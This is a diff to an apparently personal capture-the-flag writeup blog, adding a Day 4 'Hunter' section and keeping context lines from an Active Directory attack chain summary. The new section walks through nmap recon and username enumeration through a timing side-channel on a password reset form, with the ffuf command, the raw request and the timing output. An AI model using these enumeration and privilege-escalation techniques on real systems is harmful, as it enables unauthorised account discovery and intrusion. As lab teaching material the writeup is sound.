@@ -18,6 +18,7 @@ I'll be keeping every day's writeup in this single post, so check back as the ca
 
 - **Day 1** - MartiniAD
 - **Day 2** - Arasaka
+- **Day 4** - Hunter (in progress)
 
 ---
 
@@ -373,4 +374,95 @@ evil-winrm-py PS C:\users\administrator\desktop> more root.txt
 fcf1dd0f08d1068a2f151fd2ec5ecf05
 ```
 
-Another tidy chain: `faraday` to kerberoast `alt.svc`, GenericAll to reset `Yorinobu`, GenericWrite to roast `Soulkiller.svc`, then AD CS ESC1 to impersonate the Domain Admin `the_emperor`. See you on Day 3.
+Another tidy chain: `faraday` to kerberoast `alt.svc`, GenericAll to reset `Yorinobu`, GenericWrite to roast `Soulkiller.svc`, then AD CS ESC1 to impersonate the Domain Admin `the_emperor`.
+
+> Day 3 is not out yet, so the calendar jumps ahead to Day 4 for now. I will slot Day 3 in once it drops.
+{: .prompt-info }
+
+---
+
+## Day 4 - Hunter
+
+Hunter swaps the Active Directory boxes for a Linux target running a small web portal. The interesting part so far is the password reset: it returns the same generic message for every username, but the backend leaks a valid account through a timing side-channel. This writeup covers the box up to user enumeration, which is as far as I have taken it; I will extend it once I finish the foothold.
+
+### Recon
+
+Two ports open, SSH and a Python web app served by Werkzeug (Flask):
+
+```bash
+# Nmap 7.94SVN scan initiated as: nmap -vvv -p 22,80 -4 -A -Pn 10.0.19.51
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.13 (Ubuntu Linux; protocol 2.0)
+80/tcp open  http    Werkzeug/3.1.4 Python/3.10.12
+|_http-title: HackSmarter Portal - Login
+| http-methods:
+|_  Supported Methods: OPTIONS HEAD GET
+```
+
+### The portal
+
+Port 80 serves the `HackSmarter.org` sign-in page, with a password reset linked off the login form at `/reset`.
+
+![Reset Password page](hunter-reset.png)
+
+The box also hands us a userlist of 301 names to work with:
+
+```bash
+mark@rwx:~/Desktop/Labs/HackSmarter/Hunter$ wc -l usernames.txt
+301 usernames.txt
+```
+
+The goal at this stage is to narrow those 301 down to a real account, so the reset form is the natural thing to poke at - if it behaves differently for a valid user than an invalid one, it becomes an enumeration oracle.
+
+### No obvious oracle
+
+Submitting a username, valid or not, returns the same non-committal response:
+
+```
+If an account matches that username, a reset link has been sent to the email on file.
+```
+
+That is deliberately vague and gives nothing away on its own. I tried a couple of angles to pull more out of it:
+
+- Fuzzing for additional endpoints
+- Host header injection while fuzzing usernames at `/reset`
+
+Neither led anywhere. The next idea was timing: if a username actually exists, the app presumably goes off and sends a reset email, and that extra work should take measurably longer than the fast rejection path for a user that does not exist.
+
+### Timing side-channel
+
+To test that theory I fuzzed the reset endpoint with ffuf, feeding it the captured request and the userlist. The saved request posts `username=FUZZ` to `/reset`:
+
+```
+POST /reset HTTP/1.1
+Host: 10.0.19.51
+Content-Type: application/x-www-form-urlencoded
+
+username=FUZZ
+```
+
+```bash
+mark@rwx:~/Desktop/Labs/HackSmarter/Hunter$ ffuf -request req.txt -request-proto http -w usernames.txt
+```
+
+The response size is identical across the board (`Size: 1984, Words: 468, Lines: 52`), so there is nothing to filter on in the body. The duration is the tell. Most requests cluster in the same band, roughly 280 to 490ms:
+
+```
+william       [Status: 200, Size: 1984, Words: 468, Lines: 52, Duration: 283ms]
+robert        [Status: 200, Size: 1984, Words: 468, Lines: 52, Duration: 484ms]
+charles       [Status: 200, Size: 1984, Words: 468, Lines: 52, Duration: 484ms]
+jeffrey       [Status: 200, Size: 1984, Words: 468, Lines: 52, Duration: 446ms]
+edward        [Status: 200, Size: 1984, Words: 468, Lines: 52, Duration: 479ms]
+```
+
+![ffuf timing results](hunter-ffuf.png)
+
+One name sits well outside that band, taking over a second to come back:
+
+```
+joey          [Status: 200, Size: 1984, Words: 468, Lines: 52, Duration: 1122ms]
+```
+
+That outlier is the valid account. The extra latency is the mail-sending path firing for a real user while every invalid name short-circuits. A cleaner way to run this is to sort or filter the results by duration rather than eyeballing them, but the spike for `joey` is obvious enough to pick out by hand.
+
+So we have a confirmed user, `joey`, teased out of an endpoint that was built to give nothing away. That is where my notes currently stop; the next move is to turn `joey` into a foothold (the reset flow itself, or SSH), which I will add once I have worked through it. More to come.
